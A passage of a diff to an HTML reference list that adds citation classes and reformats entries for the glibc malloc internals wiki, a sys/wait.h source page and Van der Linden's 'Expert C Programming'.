+“Overview of Malloc.” 2018. In *MallocInternals - Glibc Wiki*. Free
 Software Foundation.
 <a href="https://sourceware.org/glibc/wiki/MallocInternals">https://sourceware.org/glibc/wiki/MallocInternals</a>.
 
 </div>
 
-<div id="ref-sys/wait.h">
+<div id="ref-sys/wait.h" class="csl-entry">
 
-“Source to Sys/Wait.h.” n.d. *Sys/Wait.h Source*. superglobalmegacorp.
+“Source to Sys/Wait.h.” n.d. In *Sys/Wait.h Source*.
+Superglobalmegacorp.
 <a href="http://unix.superglobalmegacorp.com/Net2/newsrc/sys/wait.h.html">http://unix.superglobalmegacorp.com/Net2/newsrc/sys/wait.h.html</a>.
 
 </div>
 
-<div id="ref-van1994expert">
+<div id="ref-van1994expert" class="csl-entry">
 
 Van der Linden, Peter. 1994. *Expert c Programming: Deep c Secrets*.
 Prentice Hall Professional.
